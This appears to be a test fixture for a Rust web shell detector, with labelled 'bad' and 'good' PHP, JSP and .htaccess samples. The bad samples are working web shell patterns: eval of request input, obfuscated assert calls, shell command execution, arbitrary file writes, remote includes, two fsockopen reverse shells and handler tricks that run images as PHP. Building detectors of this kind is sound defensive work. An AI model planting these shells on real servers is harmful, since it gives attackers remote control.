@@ -1,0 +1,163 @@
+# Pages for webshell.rs, read when its tests run. "§" stands for "$_" and "¤"
+# for "eval", so that this file matches nobody's rule for web shells.
+== bad code direct
+<?php @¤(§POST['x']); ?>
+== bad code short tag and later
+<html><? if (isset(§GET['k'])) { ¤ ( stripslashes( §REQUEST [ 'k' ] ) ) ; } ?></html>
+== bad code decoded input
+<?php $a = base64_decode(§COOKIE['a']); /* ; */ $b = $a; ¤("?>" . $b);
+== bad code raw body
+<?php $d = file_get_contents('php://input'); ¤($d);
+== bad code header
+<?php ¤(§SERVER['HTTP_X_CMD']);
+== bad code name in pieces
+<?php $f = 'as' . "se" . chr(114) . 't'; $f(§POST[1]);
+== bad code name backwards
+<?php $f = strrev('tressa'); $x = §POST; $f($x['q']);
+== bad code name appended
+<?php $s = 'cre'; $s .= 'ate_func'; $s .= 'tion'; $g = $s('', §POST['z']); $g();
+== bad code letters of a word
+<?php $w = 'tsreva'; $f = $w[5].$w[1].$w[1].$w[3].$w[2].$w[0]; $f(§GET['a']);
+== bad code function in between
+<?php class A { function run($c) { ¤($c); } } $a = new A; $a->run(§POST['c']);
+== bad code own decoder
+<?php function dec($s, $k) { $o = $s ^ $k; return $o; } ¤(dec(base64_decode(§POST['p']), 'k'));
+== bad code property
+<?php class B { public $c; function __construct() { $this->c = §REQUEST['c']; ¤($this->c); } } new B;
+== bad code loop
+<?php foreach (§POST as $k => $v) { ¤($v); }
+== bad code callback
+<?php array_map('assert', array(§POST['c']));
+== bad code callback chosen
+<?php call_user_func(§GET['f'], §GET['a']);
+== bad code function chosen
+<?php §GET['f'](§POST['a']);
+== bad code regular expression
+<?php preg_replace('/.*/e', §POST['a'], '');
+== bad code extract
+<?php extract(§REQUEST); @$a($b);
+== bad command direct
+<pre><?= shell_exec(§GET['c']) ?></pre>
+== bad command quoted
+<?php system("sh -c '{§GET['c']}' 2>&1");
+== bad command name and pipe
+<?php $cmd = §REQUEST['cmd'] . ' 2>&1'; $h = popen($cmd, 'r'); echo fread($h, 99);
+== bad command backticks
+<?php $c = §POST['c']; echo `$c`;
+== bad command heredoc
+<?php $c = <<<X
+cd /tmp; {§POST['c']}
+X;
+passthru($c);
+== bad command default
+<?php $c = §GET['c'] ?? 'id'; \exec($c, $o);
+== bad command proc_open
+<?php $p = proc_open(trim(§POST["a"]), array(array('pipe','r')), $pipes);
+== bad file name and content
+<?php file_put_contents(§GET['n'], §POST['c']);
+== good plain page
+<?php echo htmlspecialchars(§GET['q']); include 'footer.php';
+== good quoted for the shell
+<?php $f = escapeshellarg(§GET['f']); exec('convert ' . $f . ' out.png'); exec("ls " . escapeshellarg(§POST['d']));
+== good a number
+<?php $n = (int) §GET['n']; exec("seq $n"); system('nice -n ' . intval(§GET['x']) . ' true');
+== good a choice
+<?php exec(§GET['m'] == 'a' ? 'uptime' : 'date'); $c = §GET['m'] ? 'uptime' : 'date'; system($c);
+== good a table
+<?php $t = array('a' => 'uptime'); exec($t[§GET['m']]);
+== good a method with the name
+<?php $db->exec(§POST['sql']); PDO::exec(§POST['sql']); $x->system(§GET['a']); class S { function exec($q) { return $q; } }
+== good two functions
+<?php function a() { $c = §GET['c']; echo md5($c); } function b() { $c = 'ls'; exec($c); }
+== good only in a comment or text
+<?php // ¤(§POST['x']);
+/* system(§GET['c']); */ # exec(§GET['c']);
+echo 'system(§GET["c"])'; echo "¤(\§POST['x'])";
+== good template engine
+<?php $code = file_get_contents('tpl.cache'); ¤('?>' . $code); $f = 'strlen'; $f(§GET['a']);
+== good packed but harmless
+<?php ¤(base64_decode('ZWNobyAxOw=='));
+== good route to a known function
+<?php $m = 'action_' . §GET['do']; if (method_exists($this, $m)) { $this->$m(); }
+== good upload
+<?php move_uploaded_file(§FILES['f']['tmp_name'], 'up/' . basename(§FILES['f']['name'])); file_put_contents('log.txt', §POST['m']);
+== good xml
+<?xml version="1.0"?><a>system($x)</a>
+== badjsp command
+<%@ page import="java.util.*,java.io.*"%><% Process p = Runtime.getRuntime().exec(request.getParameter("cmd")); %>
+== badjsp escaped
+<% String c = request.getParameter("c"); new ProcessB\u0075ilder(new String[]{"sh","-c",c}).start(); %>
+== badjsp class
+<% byte[] b = d(request.getReader().readLine()); new U(this.getClass().getClassLoader()).defineClass(b, 0, b.length).newInstance(); %>
+== goodjsp page
+<% String q = request.getParameter("q"); out.print(esc(q)); // Runtime.getRuntime().exec( %>
+== goodjsp own command
+<% Runtime.getRuntime().exec("uptime"); %>
+== bad code by letters in braces
+<?php $w=urldecode('%61%73%65%72%74'); $f=$w{0}.$w{1}.$w{1}.$w{2}.$w{3}.$w{4}; $f(§POST['x']);
+== bad code name by xor
+<?php $a = ('!'^'@').'ssert'; $b='_'.'PO'.'ST'; $c=$$b; $a($c['x']);
+== bad code in braces
+<?php ${'f'} = 'assert'; $f(${'_P'.'OST'}['a']);
+== bad code replacement
+<?php $w = §POST['ice']; preg_replace('/ad/e','@'.str_rot13('riny').'($w)', 'add');
+== bad code made function
+<?php $f = create_function('$x', 'ev'.'al($x);'); $f(§REQUEST['q']);
+== bad code made function unpacks
+<?php $f = create_function('$x,$y', 'ev'.'al(base64_'.'decode($x));'); $f('ZXZhbCgkX1BPU1RbMV0pOw==', 'a');
+== bad code name without quotes
+<?php call_user_func_array(assert, array(§POST['x']));
+== bad code names of the request
+<?php foreach (array('_GET','_POST') as $r) { foreach ($$r as $k => $v) { $$k = $v; } } if ($act == 'x') ¤($code);
+== bad command global
+<?php $cmd = §GET['c']; function go() { global $cmd; system($cmd); } go();
+== bad command environment
+<?php passthru(getenv("HTTP_ACCEPT_LANGUAGE"));
+== bad command back
+<?php $s = fsockopen('192.0.2.1', 99); while (!feof($s)) { $c = fgets($s, 1024); $o = `$c`; fputs($s, $o); }
+== bad command back with pipes
+<?php $s = fsockopen($ip, $port, $e, $m, 30); $p = proc_open('/bin/sh -i', $d, $pipes); while (1) { if (in_array($s, $r)) { $input = fread($s, 1400); fwrite($pipes[0], $input); } }
+== bad command after another value
+<?php $c = 'ls'; if (isset(§GET['c'])) { $c = §GET['c']; } system($c);
+== bad include
+<?php include(§GET['p']);
+== bad code constructor
+<?php $post=file_get_contents("php://input"); $t="base64_"."decode"; $post=$t($post.""); for($i=0;$i<strlen($post);$i++) { $post[$i] = $post[$i]^$key[$i+1&15]; } $arr=explode('|',$post); $p=$arr[1]; class C{public function __construct($p) {¤($p."");}} @new C($p);
+== bad code called object
+<?php $p = explode('|', openssl_decrypt(file_get_contents("php://input"), "AES128", $key)); class C{public function __invoke($p) {¤($p."");}} @call_user_func(new C(), $p[1]);
+== bad code own function by name
+<?php function go($a) { ¤($a); } call_user_func('go', §POST['a']);
+== good constructor of another class
+<?php class A { function __construct($x) { ¤($x); } } class B { function __construct($x) { $this->n = $x; } } new B(§GET['n']); new A('1;');
+== good closure that calls itself
+<?php $r = function ($v) use (&$r) { foreach ($v as $k => $x) { $o[$k] = is_array($x) ? $r($x) : $x; } return $o; }; $q = $r(§GET);
+== good another key of the array
+<?php $c = $all[1]; $c['n'] = §GET['n']; call_user_func_array($c['callback'], $c['params']); call_user_func($c['callback'], §GET['x']);
+== good cleaned later
+<?php $c = §GET['c']; $c = preg_replace('/[^a-z]/', '', $c); system('id ' . $c);
+== good include by part
+<?php include('pages/' . §GET['p'] . '.php');
+== good reads from a mail server
+<?php $s = fsockopen('mail', 25); $l = fgets($s, 512); fputs($s, "HELO x"); exec('date');
+== badjsp reflection
+<% String s = request.getParameter("q"); Class c = Class.forName(new String(new byte[]{106,97})); c.getMethod(new String(b), String.class).invoke(null, new Object[]{s}); %>
+== badjsp upload
+<% if(request.getParameter("f")!=null)(new java.io.FileOutputStream(application.getRealPath("/")+request.getParameter("f"))).write(request.getParameter("t").getBytes()); %>
+== badjsp upload by variables
+<% String p=request.getParameter("path"); String c=new String(request.getParameter("content").getBytes("x")); FileOutputStream o=new FileOutputStream(p); o.write(c.getBytes()); %>
+== badht pictures run
+AddType application/x-httpd-php .jpg
+== badht handler
+<FilesMatch "\.(gif|png)$">
+ SetHandler application/x-httpd-php
+</FilesMatch>
+== badht prepend
+auto_prepend_file = php://input
+== goodht usual
+AddHandler application/x-httpd-php82 .php .phtml
+RewriteRule ^index\.jpg$ - [L]
+<FilesMatch \.php$>
+ SetHandler "proxy:unix:/run/php-fpm.sock|fcgi://localhost"
+</FilesMatch>
+== goodht firewall
+auto_prepend_file = '/var/www/html/wordfence-waf.php'
